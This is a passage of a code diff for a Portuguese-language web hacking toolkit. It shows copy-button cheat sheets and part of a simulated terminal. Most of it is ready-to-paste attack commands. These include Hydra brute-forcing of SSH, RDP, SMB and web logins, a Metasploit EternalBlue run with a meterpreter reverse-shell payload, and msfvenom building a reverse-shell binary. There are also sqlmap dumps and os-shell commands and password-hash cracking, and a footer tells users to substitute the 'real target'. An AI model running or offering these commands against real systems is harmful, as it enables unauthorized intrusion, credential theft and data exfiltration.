+  <button class="copy-btn" onclick="copiarTexto('nmap -sV -oX relatorio.xml alvo.com')">📋 COPIAR</button>
+</div>`;
+  }
+  else if (modulo === 'hydra') {
+    html = `<div style="color:var(--gold);font-size:11px;margin-bottom:4px">🔫 HYDRA - Bruteforce de senhas (teste cada serviço):</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>SSH</b> - Tenta quebrar senha SSH (porta 22). -l = usuário único, -L = lista de usuários, -P = wordlist.</div>
+  <span class="cmd-code">hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://192.168.1.100</span>
+  <button class="copy-btn" onclick="copiarTexto('hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://192.168.1.100')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>FTP</b> - Bruteforce no FTP (porta 21). Muito comum em servidores mal configurados.</div>
+  <span class="cmd-code">hydra -l admin -P /usr/share/wordlists/rockyou.txt ftp://192.168.1.100</span>
+  <button class="copy-btn" onclick="copiarTexto('hydra -l admin -P /usr/share/wordlists/rockyou.txt ftp://192.168.1.100')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>MySQL</b> - Bruteforce no banco MySQL (porta 3306). root é o usuário padrão.</div>
+  <span class="cmd-code">hydra -l root -P /usr/share/wordlists/rockyou.txt mysql://192.168.1.100</span>
+  <button class="copy-btn" onclick="copiarTexto('hydra -l root -P /usr/share/wordlists/rockyou.txt mysql://192.168.1.100')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>HTTP POST Form</b> - Bruteforce em formulário web. Ajuste os parâmetros: user, pass, e mensagem de erro (F=fail).</div>
+  <span class="cmd-code">hydra -l admin -P wordlist.txt 192.168.1.100 http-post-form "/login:user=^USER^&pass=^PASS^:F=incorrect"</span>
+  <button class="copy-btn" onclick="copiarTexto('hydra -l admin -P wordlist.txt 192.168.1.100 http-post-form \"/login:user=^USER^&pass=^PASS^:F=incorrect\"')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>HTTP GET Basic Auth</b> - Bruteforce em autenticação HTTP básica (Apache .htpasswd).</div>
+  <span class="cmd-code">hydra -l admin -P wordlist.txt http-get://192.168.1.100/admin</span>
+  <button class="copy-btn" onclick="copiarTexto('hydra -l admin -P wordlist.txt http-get://192.168.1.100/admin')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>RDP</b> - Bruteforce no Remote Desktop do Windows (porta 3389).</div>
+  <span class="cmd-code">hydra -l administrator -P wordlist.txt rdp://192.168.1.100</span>
+  <button class="copy-btn" onclick="copiarTexto('hydra -l administrator -P wordlist.txt rdp://192.168.1.100')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>SMB</b> - Bruteforce no Windows SMB (porta 445), compartilhamentos de rede.</div>
+  <span class="cmd-code">hydra -l administrator -P wordlist.txt smb://192.168.1.100</span>
+  <button class="copy-btn" onclick="copiarTexto('hydra -l administrator -P wordlist.txt smb://192.168.1.100')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>PostgreSQL</b> - Bruteforce no banco PostgreSQL (porta 5432).</div>
+  <span class="cmd-code">hydra -l postgres -P wordlist.txt postgres://192.168.1.100</span>
+  <button class="copy-btn" onclick="copiarTexto('hydra -l postgres -P wordlist.txt postgres://192.168.1.100')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>RDP com domínio</b> - Se o RDP exigir domínio, adicione -m.</div>
+  <span class="cmd-code">hydra -l usuario -P wordlist.txt -m 'DOMINIO' rdp://192.168.1.100</span>
+  <button class="copy-btn" onclick="copiarTexto('hydra -l usuario -P wordlist.txt -m DOMINIO rdp://192.168.1.100')">📋 COPIAR</button>
+</div>`;
+  }
+  else if (modulo === 'metasploit') {
+    html = `<div style="color:var(--gold);font-size:11px;margin-bottom:4px">💥 METASPLOIT - Comandos para o console msfconsole:</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 Iniciar o Metasploit Framework (-q = modo quieto, sem banner).</div>
+  <span class="cmd-code">msfconsole -q</span>
+  <button class="copy-btn" onclick="copiarTexto('msfconsole -q')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Buscar exploit</b> - Procura por nome, CVE ou serviço (ex: search eternal, search heartbleed).</div>
+  <span class="cmd-code">search eternalblue</span>
+  <button class="copy-btn" onclick="copiarTexto('search eternalblue')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Selecionar exploit</b> - Carrega o módulo de exploit escolhido.</div>
+  <span class="cmd-code">use exploit/windows/smb/ms17_010_eternalblue</span>
+  <button class="copy-btn" onclick="copiarTexto('use exploit/windows/smb/ms17_010_eternalblue')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Ver opções</b> - Mostra todas as configurações necessárias do exploit.</div>
+  <span class="cmd-code">show options</span>
+  <button class="copy-btn" onclick="copiarTexto('show options')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>RHOSTS</b> - Define o IP ou domínio do alvo.</div>
+  <span class="cmd-code">set RHOSTS 192.168.1.100</span>
+  <button class="copy-btn" onclick="copiarTexto('set RHOSTS 192.168.1.100')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>LHOST</b> - Seu IP (para receber a reverse shell).</div>
+  <span class="cmd-code">set LHOST 192.168.1.50</span>
+  <button class="copy-btn" onclick="copiarTexto('set LHOST 192.168.1.50')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>LPORT</b> - Porta local para reverse shell (4444 recomendado).</div>
+  <span class="cmd-code">set LPORT 4444</span>
+  <button class="copy-btn" onclick="copiarTexto('set LPORT 4444')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>PAYLOAD</b> - Define o payload (a carga executada no alvo). Escolha conforme o OS.</div>
+  <span class="cmd-code">set PAYLOAD windows/x64/meterpreter/reverse_tcp</span>
+  <button class="copy-btn" onclick="copiarTexto('set PAYLOAD windows/x64/meterpreter/reverse_tcp')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>EXECUTAR</b> - Dispara o exploit contra o alvo.</div>
+  <span class="cmd-code">exploit</span>
+  <button class="copy-btn" onclick="copiarTexto('exploit')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Executar em background</b> - Executa sem travar o console (-j = job).</div>
+  <span class="cmd-code">exploit -j</span>
+  <button class="copy-btn" onclick="copiarTexto('exploit -j')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Sessões</b> - Lista todas as sessões abertas.</div>
+  <span class="cmd-code">sessions -l</span>
+  <button class="copy-btn" onclick="copiarTexto('sessions -l')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Interagir</b> - Entra na sessão (troque 1 pelo ID da sessão).</div>
+  <span class="cmd-code">sessions -i 1</span>
+  <button class="copy-btn" onclick="copiarTexto('sessions -i 1')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Auxiliary Scanner SMB</b> - Scan SMB version sem exploit.</div>
+  <span class="cmd-code">use auxiliary/scanner/smb/smb_version</span>
+  <button class="copy-btn" onclick="copiarTexto('use auxiliary/scanner/smb/smb_version')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>msfvenom</b> - Gera payload externo (fora do msfconsole). Exe, php, py, elf, etc.</div>
+  <span class="cmd-code">msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=192.168.1.50 LPORT=4444 -f elf > shell.elf</span>
+  <button class="copy-btn" onclick="copiarTexto('msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=192.168.1.50 LPORT=4444 -f elf > shell.elf')">📋 COPIAR</button>
+</div>`;
+  }
+  else if (modulo === 'curl') {
+    html = `<div style="color:var(--gold);font-size:11px;margin-bottom:4px">📡 CURL - Requisições web para análise:</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Headers HTTP</b> - Mostra cabeçalhos de resposta (-I = head only, -s = silent).</div>
+  <span class="cmd-code">curl -sI https://dominio.com</span>
+  <button class="copy-btn" onclick="copiarTexto('curl -sI https://dominio.com')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Baixar HTML</b> - Obtém o código fonte completo (-s = silencioso).</div>
+  <span class="cmd-code">curl -s https://dominio.com</span>
+  <button class="copy-btn" onclick="copiarTexto('curl -s https://dominio.com')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>POST request</b> - Envia formulário via POST (simula login).</div>
+  <span class="cmd-code">curl -s -X POST -d "user=admin&pass=123" https://dominio.com/login</span>
+  <button class="copy-btn" onclick="copiarTexto('curl -s -X POST -d \"user=admin&pass=123\" https://dominio.com/login')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Com cookies</b> - Salva cookies e reusa (-c = criar, -b = enviar).</div>
+  <span class="cmd-code">curl -s -c cookies.txt -b cookies.txt https://dominio.com/login</span>
+  <button class="copy-btn" onclick="copiarTexto('curl -s -c cookies.txt -b cookies.txt https://dominio.com/login')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Follow redirect</b> - Segue redirecionamentos (-L) e mostra headers.</div>
+  <span class="cmd-code">curl -sIL https://dominio.com</span>
+  <button class="copy-btn" onclick="copiarTexto('curl -sIL https://dominio.com')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>User Agent custom</b> - Muda o user-agent para parecer outro navegador.</div>
+  <span class="cmd-code">curl -s -A "Mozilla/5.0 (Windows NT 10.0; Win64; x64)" https://dominio.com</span>
+  <button class="copy-btn" onclick="copiarTexto('curl -s -A \"Mozilla/5.0 (Windows NT 10.0; Win64; x64)\" https://dominio.com')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Timeout</b> - Limita o tempo máximo de espera (--connect-timeout segundos).</div>
+  <span class="cmd-code">curl -s --connect-timeout 5 https://dominio.com</span>
+  <button class="copy-btn" onclick="copiarTexto('curl -s --connect-timeout 5 https://dominio.com')">📋 COPIAR</button>
+</div>`;
+  }
+  else if (modulo === 'dns') {
+    html = `<div style="color:var(--gold);font-size:11px;margin-bottom:4px">🔍 DNS - Consultas de DNS completas:</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Registro A</b> - Descobre o(s) IP(s) do domínio.</div>
+  <span class="cmd-code">dig dominio.com A +short</span>
+  <button class="copy-btn" onclick="copiarTexto('dig dominio.com A +short')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Registro MX</b> - Servidores de email do domínio.</div>
+  <span class="cmd-code">dig dominio.com MX +short</span>
+  <button class="copy-btn" onclick="copiarTexto('dig dominio.com MX +short')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Registro NS</b> - Servidores DNS autoritativos do domínio.</div>
+  <span class="cmd-code">dig dominio.com NS +short</span>
+  <button class="copy-btn" onclick="copiarTexto('dig dominio.com NS +short')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Registro TXT</b> - Registros TXT (SPF, DKIM, verificação de domínio).</div>
+  <span class="cmd-code">dig dominio.com TXT +short</span>
+  <button class="copy-btn" onclick="copiarTexto('dig dominio.com TXT +short')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Registro CNAME</b> - Apelidos/alias do domínio.</div>
+  <span class="cmd-code">dig dominio.com CNAME +short</span>
+  <button class="copy-btn" onclick="copiarTexto('dig dominio.com CNAME +short')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>ANY</b> - Todos os registros disponíveis de uma vez.</div>
+  <span class="cmd-code">dig dominio.com ANY +short</span>
+  <button class="copy-btn" onclick="copiarTexto('dig dominio.com ANY +short')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>DNS Brute Force</b> - Tenta resolver subdomínios comuns de uma wordlist.</div>
+  <span class="cmd-code">for sub in $(cat wordlist.txt); do host $sub.dominio.com; done</span>
+  <button class="copy-btn" onclick="copiarTexto('for sub in $(cat wordlist.txt); do host $sub.dominio.com; done')">📋 COPIAR</button>
+</div>`;
+  }
+  else if (modulo === 'sub') {
+    html = `<div style="color:var(--gold);font-size:11px;margin-bottom:4px">🔎 SUBDOMÍNIOS - Ferramentas para encontrar subdomínios:</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Sublist3r</b> - Usa vários motores (Google, Yahoo, Baidu, Virustotal, etc).</div>
+  <span class="cmd-code">sublist3r -d dominio.com -o subdomains.txt</span>
+  <button class="copy-btn" onclick="copiarTexto('sublist3r -d dominio.com -o subdomains.txt')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Amass</b> - Ferramenta avançada da OWASP. Múltiplas fontes + API.</div>
+  <span class="cmd-code">amass enum -d dominio.com -o sub_amass.txt</span>
+  <button class="copy-btn" onclick="copiarTexto('amass enum -d dominio.com -o sub_amass.txt')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>crt.sh (certificados SSL)</b> - Busca subdomínios via certificados SSL. Gratuito e não precisa de API key.</div>
+  <span class="cmd-code">curl -s "https://crt.sh/?q=%25.dominio.com&output=json" | jq -r '.[].name_value' | sort -u</span>
+  <button class="copy-btn" onclick="copiarTexto('curl -s \"https://crt.sh/?q=%25.dominio.com&output=json\" | jq -r '\''.[].name_value'\'' | sort -u')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Gobuster DNS</b> - Bruteforce de subdomínios (rápido, multi-thread).</div>
+  <span class="cmd-code">gobuster dns -d dominio.com -w /usr/share/wordlists/dns/subdomains-top1million-5000.txt -t 50</span>
+  <button class="copy-btn" onclick="copiarTexto('gobuster dns -d dominio.com -w /usr/share/wordlists/dns/subdomains-top1million-5000.txt -t 50')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>DNS Recon</b> - Scan básico de subdomínios com wordlist padrão.</div>
+  <span class="cmd-code">dnsrecon -d dominio.com -D /usr/share/wordlists/dns/subdomains-top1million-5000.txt -t brt</span>
+  <button class="copy-btn" onclick="copiarTexto('dnsrecon -d dominio.com -D /usr/share/wordlists/dns/subdomains-top1million-5000.txt -t brt')">📋 COPIAR</button>
+</div>`;
+  }
+  else if (modulo === 'sqlmap') {
+    html = `<div style="color:var(--gold);font-size:11px;margin-bottom:4px">🗄️ SQLMAP - Injeção SQL automatizada:</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Teste básico</b> - Detecta SQL injection automaticamente (-u = URL alvo).</div>
+  <span class="cmd-code">sqlmap -u "https://dominio.com/pagina?id=1" --batch</span>
+  <button class="copy-btn" onclick="copiarTexto('sqlmap -u \"https://dominio.com/pagina?id=1\" --batch')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Listar bancos</b> - Enumera todos os bancos de dados do servidor.</div>
+  <span class="cmd-code">sqlmap -u "https://dominio.com/pagina?id=1" --dbs --batch</span>
+  <button class="copy-btn" onclick="copiarTexto('sqlmap -u \"https://dominio.com/pagina?id=1\" --dbs --batch')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Listar tabelas</b> - Mostra tabelas de um banco específico (-D = database).</div>
+  <span class="cmd-code">sqlmap -u "https://dominio.com/pagina?id=1" -D nome_banco --tables --batch</span>
+  <button class="copy-btn" onclick="copiarTexto('sqlmap -u \"https://dominio.com/pagina?id=1\" -D nome_banco --tables --batch')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Dump tabela</b> - Extrai TODOS os dados de uma tabela específica.</div>
+  <span class="cmd-code">sqlmap -u "https://dominio.com/pagina?id=1" -D nome_banco -T usuarios --dump --batch</span>
+  <button class="copy-btn" onclick="copiarTexto('sqlmap -u \"https://dominio.com/pagina?id=1\" -D nome_banco -T usuarios --dump --batch')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Shell interativo</b> - Tenta obter shell via SQL injection (--os-shell).</div>
+  <span class="cmd-code">sqlmap -u "https://dominio.com/pagina?id=1" --os-shell --batch</span>
+  <button class="copy-btn" onclick="copiarTexto('sqlmap -u \"https://dominio.com/pagina?id=1\" --os-shell --batch')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Com cookie</b> - Se o site requer login, use --cookie.</div>
+  <span class="cmd-code">sqlmap -u "https://dominio.com/pagina?id=1" --cookie="PHPSESSID=abc123" --batch</span>
+  <button class="copy-btn" onclick="copiarTexto('sqlmap -u \"https://dominio.com/pagina?id=1\" --cookie=\"PHPSESSID=abc123\" --batch')">📋 COPIAR</button>
+</div>`;
+  }
+  else if (modulo === 'john') {
+    html = `<div style="color:var(--gold);font-size:11px;margin-bottom:4px">🔐 JOHN THE RIPPER - Quebra de hashes:</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Identificar hash</b> - Descobre o tipo do hash automaticamente.</div>
+  <span class="cmd-code">john --identify hash.txt</span>
+  <button class="copy-btn" onclick="copiarTexto('john --identify hash.txt')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Quebra simples</b> - Tenta quebrar senhas do arquivo hash.txt com wordlist rockyou.</div>
+  <span class="cmd-code">john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt</span>
+  <button class="copy-btn" onclick="copiarTexto('john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Quebra com regras</b> - Aplica mutações na wordlist (maiúsculas, números, substituições).</div>
+  <span class="cmd-code">john --wordlist=wordlist.txt --rules hash.txt</span>
+  <button class="copy-btn" onclick="copiarTexto('john --wordlist=wordlist.txt --rules hash.txt')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Quebra de ZIP</b> - Extrai hash de arquivo ZIP protegido por senha.</div>
+  <span class="cmd-code">zip2john arquivo.zip > hash_zip.txt && john --wordlist=rockyou.txt hash_zip.txt</span>
+  <button class="copy-btn" onclick="copiarTexto('zip2john arquivo.zip > hash_zip.txt && john --wordlist=rockyou.txt hash_zip.txt')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Quebra de RAR</b> - Extrai hash de arquivo RAR protegido.</div>
+  <span class="cmd-code">rar2john arquivo.rar > hash_rar.txt && john --wordlist=rockyou.txt hash_rar.txt</span>
+  <button class="copy-btn" onclick="copiarTexto('rar2john arquivo.rar > hash_rar.txt && john --wordlist=rockyou.txt hash_rar.txt')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Quebra de SSH private key</b> - Tenta quebrar senha de chave SSH.</div>
+  <span class="cmd-code">ssh2john id_rsa > hash_ssh.txt && john --wordlist=rockyou.txt hash_ssh.txt</span>
+  <button class="copy-btn" onclick="copiarTexto('ssh2john id_rsa > hash_ssh.txt && john --wordlist=rockyou.txt hash_ssh.txt')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Mostrar senhas encontradas</b> - Lista senhas já quebradas.</div>
+  <span class="cmd-code">john --show hash.txt</span>
+  <button class="copy-btn" onclick="copiarTexto('john --show hash.txt')">📋 COPIAR</button>
+</div>`;
+  }
+  else if (modulo === 'instalar') {
+    html = `<div style="color:var(--gold);font-size:11px;margin-bottom:4px">📦 INSTALAÇÃO - Comandos para preparar seu Kali Linux:</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Atualizar sistema</b> - Sempre faça isso primeiro.</div>
+  <span class="cmd-code">sudo apt update && sudo apt upgrade -y</span>
+  <button class="copy-btn" onclick="copiarTexto('sudo apt update && sudo apt upgrade -y')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Instalar NMAP</b> - Scanner de portas.</div>
+  <span class="cmd-code">sudo apt install nmap -y</span>
+  <button class="copy-btn" onclick="copiarTexto('sudo apt install nmap -y')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Instalar Hydra</b> - Bruteforce de autenticação.</div>
+  <span class="cmd-code">sudo apt install hydra -y</span>
+  <button class="copy-btn" onclick="copiarTexto('sudo apt install hydra -y')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Instalar Metasploit</b> - Framework de exploits.</div>
+  <span class="cmd-code">curl https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/templates/metasploit-framework-wrappers/msfupdate.erb > msfinstall && chmod +x msfinstall && sudo ./msfinstall</span>
+  <button class="copy-btn" onclick="copiarTexto('curl https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/templates/metasploit-framework-wrappers/msfupdate.erb > msfinstall && chmod +x msfinstall && sudo ./msfinstall')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Instalar SQLMap</b> - Injeção SQL automatizada.</div>
+  <span class="cmd-code">sudo apt install sqlmap -y</span>
+  <button class="copy-btn" onclick="copiarTexto('sudo apt install sqlmap -y')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Instalar John The Ripper</b> - Quebra de hashes.</div>
+  <span class="cmd-code">sudo apt install john -y</span>
+  <button class="copy-btn" onclick="copiarTexto('sudo apt install john -y')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Instalar Sublist3r</b> - Enumeração de subdomínios.</div>
+  <span class="cmd-code">sudo apt install sublist3r -y</span>
+  <button class="copy-btn" onclick="copiarTexto('sudo apt install sublist3r -y')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Instalar Amass</b> - Mapeamento de superfície de ataque.</div>
+  <span class="cmd-code">sudo apt install amass -y</span>
+  <button class="copy-btn" onclick="copiarTexto('sudo apt install amass -y')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Instalar Gobuster</b> - Bruteforce de diretórios e DNS.</div>
+  <span class="cmd-code">sudo apt install gobuster -y</span>
+  <button class="copy-btn" onclick="copiarTexto('sudo apt install gobuster -y')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Instalar WhatWeb</b> - Identificação de tecnologias web.</div>
+  <span class="cmd-code">sudo apt install whatweb -y</span>
+  <button class="copy-btn" onclick="copiarTexto('sudo apt install whatweb -y')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Instalar WPScan</b> - Scanner de WordPress.</div>
+  <span class="cmd-code">sudo apt install wpscan -y</span>
+  <button class="copy-btn" onclick="copiarTexto('sudo apt install wpscan -y')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Wordlists rockyou</b> - Se não tiver, extraia.</div>
+  <span class="cmd-code">sudo gunzip /usr/share/wordlists/rockyou.txt.gz || sudo apt install wordlist -y</span>
+  <button class="copy-btn" onclick="copiarTexto('sudo gunzip /usr/share/wordlists/rockyou.txt.gz')">📋 COPIAR</button>
+</div>
+<div class="cmd-block">
+  <div class="cmd-desc">📌 <b>Instalar tudo de uma vez</b> - Todas as ferramentas essenciais em um comando.</div>
+  <span class="cmd-code">sudo apt install -y nmap hydra sqlmap john sublist3r amass gobuster whatweb wpscan curl wget dnsutils</span>
+  <button class="copy-btn" onclick="copiarTexto('sudo apt install -y nmap hydra sqlmap john sublist3r amass gobuster whatweb wpscan curl wget dnsutils')">📋 COPIAR</button>
+</div>`;
+  }
+  
+  html += `<div style="color:#888;font-size:9px;margin-top:4px;border-top:1px solid #003311;padding-top:3px">💡 Copie cada comando individualmente e cole no seu terminal Linux. Substitua "dominio.com", "192.168.1.100" pelo alvo real.</div>`;
+  
+  out.innerHTML = html;
+  log('📋 módulo carregado: ' + modulo);
+}
+
+// ===== MOBILE =====
+function toggleMobileView(view) {
+ const left = document.getElementById('leftCol');
+ const right = document.getElementById('rightCol');
+ if (window.innerWidth > 768) return;
+ left.style.display = (view === 'navegador' || view === 'comandos' || view === 'terminal' || view === 'downloads') ? 'flex' : 'none';
+ right.style.display = (view === 'iframes' || view === 'downloads') ? 'flex' : 'none';
+ if (view === 'downloads') { left.style.display = 'flex'; right.style.display = 'flex'; }
+ log('mobile: ' + view);
+}
+
+// ===== NAVEGAÇÃO =====
+function renderTabs() {
+ document.getElementById('tabs').innerHTML = tabs.map(function(t,i) {
+  return '<button onclick="switchTab(' + i + ')" style="font-size:9px;padding:2px 5px;' + (i === active ? 'background:#003311;border-color:var(--green)' : '') + '">' + t.title + '</button>';
+ }).join(' ');
+}
+
+function switchTab(i) {
+ active = i;
+ document.getElementById('viewer').src = tabs[i].url;
+ document.getElementById('urlbar').value = tabs[i].url;
+ renderTabs();
+}
+
+function newTab() {
+ var n = tabs.length + 1;
+ var title = 'A' + (n < 10 ? '0' + n : n);
+ tabs.push({title: title, url: document.getElementById('urlbar').value || 'https://archive.org'});
+ renderTabs();
+ switchTab(tabs.length - 1);
+}
+
+function closeTab() {
+ if (tabs.length <= 1) return;
+ tabs.splice(active, 1);
+ if (active >= tabs.length) active = tabs.length - 1;
+ switchTab(active);
+}
+
+function ghostNavigate() {
+ var u = document.getElementById('urlbar').value;
+ if (u && !u.startsWith('http')) u = 'https://' + u;
+ document.getElementById('viewer').src = u;
+ document.getElementById('viewerLabel').textContent = '📦 ' + u.replace('https://','').substring(0,40);
+ log('→ ' + u);
+}
+
+function changeMirror() {
+ var v = mirrorMap[document.getElementById('mirror').value];
+ if (v) { document.getElementById('urlbar').value = v; ghostNavigate(); }
+}
+
+function goSite(url) {
+ document.getElementById('urlbar').value = url;
+ ghostNavigate();
+}
+
+function log(t) {
+ var c = document.getElementById('console');
+ c.innerHTML = '<span style="color:#888">[' + new Date().toLocaleTimeString() + ']</span> ' + t + '<br>' + c.innerHTML;
+ if (c.children.length > 50) c.innerHTML = c.children.slice(0, 50).join('');
+}
+
+// ===== TERMINAL =====
+function getTerm() { return document.getElementById('realTerminal'); }
+function getTermInput() { return document.getElementById('realTerminalInput'); }
+
+function execRealTerminal() {
+ var inp = getTermInput().value.trim();
+ if (!inp) return;
+ var term = getTerm();
+ term.innerHTML += '<span style="color:var(--term)">lua:~$</span> ' + inp + '<br>';
+ getTermInput().value = '';
+ var c = inp.toLowerCase();
+
+ if (c === 'help' || c === '?') {
+  term.innerHTML += '<span style="color:var(--green)">Comandos:</span><br><span style="color:#888">nmap alvo | whois dominio | dig dominio | hydra alvo serv user pass | curl url | ping alvo | geo | dns dominio | sub dominio | archive dominio | ports dominio | clear</span><br>';
+  scrollTerm(); return;
+ }
+ if (c === 'clear' || c === 'cls') { clearRealTerminal(); return; }
+ 
+ if (c.startsWith('nmap')) {
+  var parts = inp.split(' ');
+  var target = parts[1] || document.getElementById('urlbar').value.replace('https://','').replace('http://','').split('/')[0];
+  if (!target || target === 'nmap') { term.innerHTML += '<span style="color:#ff4444">Use: nmap dominio.com</span><br>'; scrollTerm(); return; }
+  term.innerHTML += '<span style="color:#888">→ NMAP ' + target + ' (via API Hackertarget)...</span><br>';
+  scrollTerm();
+  fetch(corsProxy + encodeURIComponent('https://api.hackertarget.com/nmap/?q=' + target))
+   .then(function(r){ return r.text(); })
+   .then(function(text) {
+    var lines = text.split('\n').slice(0, 12);
+    term.innerHTML += '<span style="color:var(--green)">' + lines.join('<br>') + '</span><br>';
+    localStorage.setItem('lua_nmap_log', text);
+    scrollTerm();
+   })
+   .catch(function() {
+    term.innerHTML += '<span style="color:#ffaa00">Falha na API. Comando para Linux: nmap -sV -sC -T4 ' + target + '</span><br>';
+    scrollTerm();
+   });
+  return;
+ }
+
+ if (c.startsWith('whois')) {
+  var parts = inp.split(' ');
+  var d = parts[1] || document.getElementById('urlbar').value.replace('https://','').replace('http://','').split('/')[0];
+  if (!d || d === 'whois') { term.innerHTML += '<span style="color:#ff4444">Use: whois dominio.com</span><br>'; scrollTerm(); return; }
+  term.innerHTML += '<span style="color:#888">→ WHOIS ' + d + '...</span><br>';
+  scrollTerm();
+  fetch('https://who-dat.as93.net/' + d)
+   .then(function(r){ return r.json(); })
+   .then(function(data) {
+    var o = '';
+    if (data.registrar) o += 'Registrar: ' + data.registrar + '<br>';
+    if (data.creationDate) o += 'Criado: ' + data.creationDate + '<br>';
+    if (data.nameServers) o += 'NS: ' + data.nameServers + '<br>';
